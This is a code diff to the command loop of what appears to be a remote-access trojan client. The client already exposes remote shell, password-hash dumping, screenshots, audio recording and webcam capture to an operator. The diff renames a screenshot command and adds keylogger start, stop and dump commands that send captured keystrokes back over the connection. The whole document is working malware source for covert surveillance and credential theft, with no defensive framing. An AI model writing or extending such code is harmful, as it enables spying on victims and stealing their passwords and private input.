@@ -14,7 +14,7 @@ from common.protocol import (
     read_file_bytes,
 )
 from client.controller import get_network_config, search_file, run_shell, get_agent_help, hashdump
-from client.capture import record_audio, take_screenshot, webcam_snapshot, webcam_stream
+from client.capture import record_audio, take_screenshot, webcam_snapshot, webcam_stream,start_keylogger,stop_keylogger, get_keylogs
 
 
 def main() -> None:
@@ -96,13 +96,18 @@ def executive_loop():
                     run_shell(connection)
                 except Exception as err:
                     send_message(connection, TYPE_ERROR, f"Erreur:{err}".encode(FORMAT))
-            elif cmd[0] == "screenshoot":
+            elif cmd[0] == "screenshot":
                 try:
                     send_message(connection, TYPE_IMAGE, take_screenshot())
                 except Exception as err:
                     send_message(connection, TYPE_ERROR, f"Erreur:{err}".encode(FORMAT))
-            elif cmd[0] == "keylogger":
-                pass
+            elif len(cmd) == 2 and cmd[0] == "keylogger":
+                if cmd[1] == "start":
+                    send_message(connection, TYPE_TEXT, start_keylogger().encode(FORMAT))
+                elif cmd[1] == "stop":
+                    send_message(connection, TYPE_TEXT, stop_keylogger().encode(FORMAT))
+                elif cmd[1] == "dump":
+                    send_message(connection, TYPE_TEXT, get_keylogs().encode(FORMAT))
             elif cmd[0] == "webcam_snapshot":
                 try:
                     send_message(connection, TYPE_IMAGE, webcam_snapshot())
